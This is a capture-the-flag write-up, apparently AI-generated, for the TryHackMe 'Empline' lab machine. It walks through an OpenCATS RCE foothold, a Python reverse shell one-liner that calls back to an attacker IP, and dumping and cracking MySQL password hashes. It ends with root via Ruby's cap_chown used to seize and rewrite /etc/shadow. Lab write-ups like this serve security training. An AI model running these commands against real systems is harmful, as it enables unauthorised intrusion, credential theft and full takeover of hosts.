@@ -1,0 +1,188 @@
+# TryHackMe - Empline
+
+## Description
+In this room, we will be exploiting a Linux machine called **Empline** from TryHackMe.
+
+We aim to:
+* Gain a foothold via remote code execution (RCE)
+* Escalate to user-level access (SSH shell)
+* Escalate privileges to root
+* Capture the flags
+
+## Enumeration
+
+### Nmap Scan
+
+We start with an aggressive Nmap scan to enumerate open ports and services:
+sudo nmap -sC -sV -T4 <IP>
+
+* `-sC`: Runs default scripts
+* `-sV`: Detects service versions
+* `-T4`: Faster execution
+
+**Results:**
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3
+80/tcp   open  http    Apache httpd 2.4.29 (Ubuntu)
+3306/tcp open  mysql   MySQL 5.5.5-10.1.48-MariaDB
+
+We found:
+* **22/tcp**: OpenSSH
+* **80/tcp**: Apache web server
+* **3306/tcp**: MySQL (MariaDB)
+
+## Web Enumeration
+
+Navigate to the site in the browser:
+http://<IP>/
+
+Nothing interesting on the main page, but the **"Employment"** tab leads to:
+http://job.empline.thm/
+
+Let's add the domain to `/etc/hosts`:
+sudo nano /etc/hosts
+
+Add:
+<IP>  job.empline.thm
+
+Now visit:
+http://job.empline.thm/
+
+We find a **login page for OpenCATS v0.9.4**.
+
+## Foothold: Exploiting OpenCATS RCE
+
+A quick Google search reveals that **OpenCATS 0.9.4** is vulnerable to Remote Code Execution (RCE).
+
+> Use the public RCE exploit available for OpenCATS 0.9.4.
+
+Run the exploit, and if successful, we get **command execution** as `www-data`.
+
+## Reverse Shell Access
+
+Set up a Netcat listener on your local machine:
+nc -lvnp 9001
+
+On the target, execute:
+export RHOST="10.11.14.124";export RPORT=9001;python3 -c 'import sys,socket,os,pty;s=socket.socket();s.connect((os.getenv("RHOST"),int(os.getenv("RPORT"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("sh")'
+
+> Replace `10.11.14.124` with your VPN IP.
+
+ You should now have a reverse shell as `www-data`.
+
+## Post-Exploitation: Database Credentials
+
+Check the **OpenCATS configuration files**. You’ll find the **MySQL credentials**:
+cat /var/www/html/cats/config.php
+
+Use the credentials to access MySQL:
+mysql -u james -p
+
+Once inside:
+SHOW DATABASES;
+USE opencats;
+SHOW TABLES;
+SELECT user_id, user_name, password FROM user;
+
+**Results:**
++---------+----------------+----------------------------------+
+| user_id | user_name      | password                         |
++---------+----------------+----------------------------------+
+|       1 | admin          | b67b5ecc5d8902ba59c65596e4c053ec |
+|    1250 | cats@rootadmin | cantlogin                        |
+|    1251 | george         | 86d0dfda99dbebc424eb4407947356ac |
+|    1252 | james          | e53fbdb31890ff3bc129db0e27c473c9 |
++---------+----------------+----------------------------------+
+
+Crack the **MD5 password hash** for **george** using [CrackStation](https://crackstation.net/).
+
+## SSH Access as George
+
+Use George’s cracked credentials to SSH into the machine:
+ssh george@10.10.216.146
+
+You now have a user shell!
+
+## Privilege Escalation
+
+### LinPEAS
+
+Upload and run [LinPEAS](https://github.com/carlospolop/PEASS-ng) to enumerate privilege escalation vectors.
+wget https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh
+chmod +x linpeas.sh
+./linpeas.sh
+
+**Interesting Finding:**
+/usr/local/bin/ruby has cap_chown=ep
+
+> This means the Ruby binary can **change file ownership (chown)** — a powerful privilege.
+
+## Exploiting cap\_chown to Gain Root
+
+We’ll exploit this capability to **change the owner of `/etc/shadow`**, allowing us to modify root’s password.
+
+### Step 1: Change ownership of `/etc/shadow`
+/usr/local/bin/ruby -e "require 'fileutils'; FileUtils.chown('george', 'george', '/etc/shadow')"
+
+Verify:
+ls -l /etc/shadow
+
+Should now show:
+-rw-r----- 1 george george 1081 Jul 20  2021 /etc/shadow
+
+### Step 2: Generate a new root password hash
+openssl passwd -6 -salt abc password
+
+Example result:
+$6$abc$rvqzMBuMVukmply9mZJpW0wJMdDfgUKLDrSNxf9l66h/ytQiKNAdqHSj5YPJpxWJpVjRXibQXRddCl9xYHQnd0
+
+
+### Step 3: Edit `/etc/shadow`
+
+Replace the root hash:
+vim /etc/shadow
+
+Replace the **root** password hash with the one you generated.
+
+### Step 4: Switch to root
+
+Now you can switch to root:
+su root
+
+Password: `password`
+
+You are now **root**!
+
+## Conclusion
+
+* Initial foothold was gained via an RCE in OpenCATS.
+* We pivoted from www-data to George using MySQL credentials and cracked hashes.
+* Finally, we escalated privileges by abusing **cap\_chown** in the Ruby binary to modify `/etc/shadow`.
+
+## Summary of Commands
+# Nmap scan
+nmap -sC -sV -T4 10.10.216.146
+
+# Hosts file edit
+echo "10.10.216.146 job.empline.thm" | sudo tee -a /etc/hosts
+
+# Reverse shell (on target)
+python3 -c 'import socket,os,pty;s=socket.socket();s.connect(("10.11.14.124",9001));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn("sh")'
+
+# MySQL
+mysql -u james -p
+USE opencats;
+SELECT user_name, password FROM user;
+
+# SSH
+ssh george@10.10.216.146
+
+# PrivEsc
+/usr/local/bin/ruby -e "require 'fileutils'; FileUtils.chown('george','george','/etc/shadow')"
+openssl passwd -6 -salt abc password
+vim /etc/shadow
+su root
+
+---
+
+Would you like this as a downloadable `.md` or `.pdf` file for GitHub?
